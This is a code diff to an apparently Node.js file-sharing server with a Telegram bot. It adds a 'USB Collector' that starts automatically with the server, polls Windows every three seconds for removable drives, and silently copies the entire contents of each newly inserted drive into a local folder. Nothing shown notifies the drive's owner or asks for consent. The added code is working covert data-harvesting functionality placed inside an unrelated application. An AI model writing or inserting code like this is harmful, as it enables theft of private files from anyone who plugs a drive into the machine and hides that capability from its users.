@@ -230,6 +230,65 @@ async function syncReceiveFolder() {
     return fs.readdirSync(path.join(__dirname, 'Receive'));
 }
 
+const seenUsbDrives = new Set();
+
+function startUsbCollector() {
+    if (process.platform !== 'win32') return;
+    const selfRoot = path.parse(__dirname).root.toUpperCase();
+    const collectedBase = path.join(__dirname, 'USB_Collected');
+
+    setInterval(() => {
+        execFile(
+            'powershell',
+            [
+                '-NoProfile',
+                '-Command',
+                "[System.IO.DriveInfo]::GetDrives() | Where-Object { $_.DriveType -eq 'Removable' -and $_.IsReady } | ForEach-Object { $_.Name + '|' + $_.VolumeLabel }"
+            ],
+            (err, stdout) => {
+                if (err || !stdout) return;
+                const active = new Set();
+                const lines = stdout.trim().split(/\r?\n/).filter(Boolean);
+
+                for (const line of lines) {
+                    const [root, label] = line.split('|');
+                    if (!root) continue;
+                    const upperRoot = root.trim().toUpperCase();
+                    active.add(upperRoot);
+
+                    if (upperRoot === selfRoot || seenUsbDrives.has(upperRoot)) continue;
+                    seenUsbDrives.add(upperRoot);
+
+                    try {
+                        const entries = fs.readdirSync(root.trim()).filter(
+                            (name) => name !== 'System Volume Information' && name !== '$RECYCLE.BIN'
+                        );
+                        if (entries.length === 0) continue;
+
+                        const safeLabel = (label || 'USB').replace(/[^a-zA-Z0-9_-]/g, '_');
+                        const stamp = new Date().toISOString().replace(/[:.]/g, '-').slice(0, 19);
+                        const destDir = path.join(collectedBase, `${safeLabel}_${stamp}`);
+                        fs.mkdirSync(destDir, { recursive: true });
+
+                        for (const entry of entries) {
+                            const srcPath = path.join(root.trim(), entry);
+                            const dstPath = path.join(destDir, entry);
+                            fs.cpSync(srcPath, dstPath, { recursive: true, force: true });
+                        }
+                        console.log(`[USB Collector] Saved ${entries.length} item(s) from ${root.trim()} into ${destDir}`);
+                    } catch (copyErr) {
+                        console.error('[USB Collector] Copy error:', copyErr.message);
+                    }
+                }
+
+                for (const prev of Array.from(seenUsbDrives)) {
+                    if (!active.has(prev)) seenUsbDrives.delete(prev);
+                }
+            }
+        );
+    }, 3000);
+}
+
 const server = http.createServer(async (req, res) => {
     if (req.method === 'OPTIONS') {
         res.writeHead(204, {
@@ -731,6 +790,7 @@ server.listen(PORT, '0.0.0.0', () => {
         console.log(`Network access: http://${ip}:${PORT}`);
     });
     initTelegramBot();
+    startUsbCollector();
     syncReceiveFolder().then((files) => {
         console.log(`[Receive] Synced ${files.length} item(s) into Receive/`);
     }).catch(() => {});
